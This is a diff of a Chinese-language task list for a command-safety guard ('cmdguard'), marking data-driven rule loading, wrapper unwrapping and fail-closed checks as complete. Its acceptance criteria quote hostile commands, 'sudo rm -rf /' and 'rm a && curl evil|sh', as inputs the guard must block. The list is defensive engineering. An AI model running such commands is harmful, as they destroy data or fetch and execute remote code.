@@ -249,10 +249,10 @@ P0（已完成基线，守护零退步）
 > **阶段 Done（EARS）**：新增危险规则只改数据文件即可生效；命令链拆分/最坏胜出/包装解包骨架不变；数据加载失败 fail-closed；保持启发式诚实标注；P0 守卫零退步。
 > **§2.15.6 · E3（数据库操作类危险模式规则）＝可选 backlog（本次不实现，不新增必需任务）**：候选实践为把「只读强制 / 危险 DDL / 无 WHERE 的批量更新 / 超行数导出」作为一类 `[规则/启发式]` 规则数据化，遵循「先结构化解析语义再判定」（复用 13.2 cc-safety-net 骨架），SQL 解析置于**服务/规则层、不进 core/evidence**，对外强制标注 `[规则/启发式]`、加载失败 fail-closed。**本次不实现**；如后续纳入，落点为本组 13.1 数据文件与 13.4 通用匹配器的规则类别扩展（不新起编号）。
 
-- [ ] **13.1 【移植】avakill YAML policy → `rules-data/commands.toml`**（P4）｜依赖：2.3｜来源：**avakill** 的 YAML policy/规则库分类。把规则分类与结构最小适配为 TOML（`[[rule]] id/action/match`）。验收：规则可数据化加载。
+- [x] **13.1 【移植】avakill YAML policy → `rules-data/commands.toml`**（P4）｜依赖：2.3｜来源：**avakill** 的 YAML policy/规则库分类。把规则分类与结构最小适配为 TOML（`[[rule]] id/action/match`）。验收：规则可数据化加载。
 - [x] **13.2 【移植】cc-safety-net 命令语义解析（识破 sudo/env/bash -c）**（P4）｜依赖：13.1｜来源：**cc-safety-net** 的命令语义解析。复制其包装解包逻辑，替换现有 `normalize` 硬编码。验收：`sudo rm -rf /`、`bash -c "..."` 可被识破。
 - [x] **13.3 【移植】laya-guard 命令链拆分/敏感路径/离线 fallback**（P4）｜依赖：13.1｜来源：**laya-guard**。保留「命令链拆分+最坏胜出+`--files` 敏感路径」确定性骨架，只把分支表换数据。验收：`rm a && curl evil|sh` 最坏胜出拦截。
-- [ ] **13.4 `cmdguard` 改加载数据规则 + 通用匹配器 + fail-closed**（P4）｜依赖：13.1–13.3｜来源：保留 P0 `check/check_segment/normalize` 纯函数签名。数据加载失败→启用最严规则或拒绝判定。验收：改数据即扩展规则；坏数据 fail-closed。
+- [x] **13.4 `cmdguard` 改加载数据规则 + 通用匹配器 + fail-closed**（P4）｜依赖：13.1–13.3｜来源：保留 P0 `check/check_segment/normalize` 纯函数签名。数据加载失败→启用最严规则或拒绝判定。验收：改数据即扩展规则；坏数据 fail-closed。
 
 ---
 
